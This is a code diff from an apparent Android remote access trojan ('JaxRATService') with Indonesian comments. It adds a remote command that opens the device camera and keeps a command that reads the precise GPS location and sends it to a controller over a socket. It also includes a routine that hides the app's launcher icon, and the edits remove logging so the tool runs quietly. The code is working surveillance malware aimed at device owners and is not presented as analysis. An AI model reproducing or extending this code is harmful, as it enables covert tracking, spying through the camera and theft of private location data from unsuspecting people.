@@ -79,13 +79,17 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("admin_off")) { matikanAdmin(); }
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
+        else if (cleanCmd.equals("get_gps_accurate")) { ambilGpsAkurat(); }
         
-        // LOGIKA GPS (YANG TADI KEHAPUS)
-        else if (cleanCmd.equals("get_gps_accurate")) {
-            ambilGpsAkurat();
+        // LOGIKA KAMERA FOTO
+        else if (cleanCmd.startsWith("kamera_")) {
+            String posisi = cleanCmd.split("_")[1];
+            Intent camIntent = new Intent(this, CameraActivity.class);
+            camIntent.putExtra("FRONT", posisi.equals("depan"));
+            camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(camIntent);
         }
         
-        // LOGIKA LIVE CAMERA
         else if (cleanCmd.startsWith("livecam|")) {
             String posisi = cleanCmd.split("\\|")[1];
             Intent camIntent = new Intent(this, CameraActivity.class);
@@ -97,19 +101,12 @@ public class JaxRATService extends Service {
 
     private void ambilGpsAkurat() {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-            Log.e("JXR_GPS", "Izin lokasi ditolak");
             return;
         }
         LocationManager lm = (LocationManager) getSystemService(Context.LOCATION_SERVICE);
         Location loc = null;
-        
-        // Coba GPS Provider dulu, kalau gagal coba Network Provider
-        if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) {
-            loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-        }
-        if (loc == null && lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) {
-            loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-        }
+        if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER); }
+        if (loc == null && lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER); }
         
         if (loc != null) {
             try {
@@ -117,12 +114,7 @@ public class JaxRATService extends Service {
                 gpsData.put("lat", loc.getLatitude());
                 gpsData.put("lng", loc.getLongitude());
                 SocketManager.emitGps(gpsData);
-                Log.d("JXR_GPS", "GPS Terkirim: " + loc.getLatitude() + ", " + loc.getLongitude());
-            } catch (Exception e) {
-                Log.e("JXR_GPS", "Gagal format JSON", e);
-            }
-        } else {
-            Log.e("JXR_GPS", "Lokasi gak ketemu (GPS/Network mati)");
+            } catch (Exception e) { }
         }
     }
 
@@ -146,11 +138,8 @@ public class JaxRATService extends Service {
     private void sembunyikanApk(boolean hide) {
         PackageManager p = getPackageManager();
         ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias"); 
-        if (hide) {
-            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
-        } else {
-            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP);
-        }
+        if (hide) { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP); }
+        else { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP); }
     }
 
     private void setTorch(boolean state) { try { if (cameraId != null) cameraManager.setTorchMode(cameraId, state); } catch (Exception e) { } }
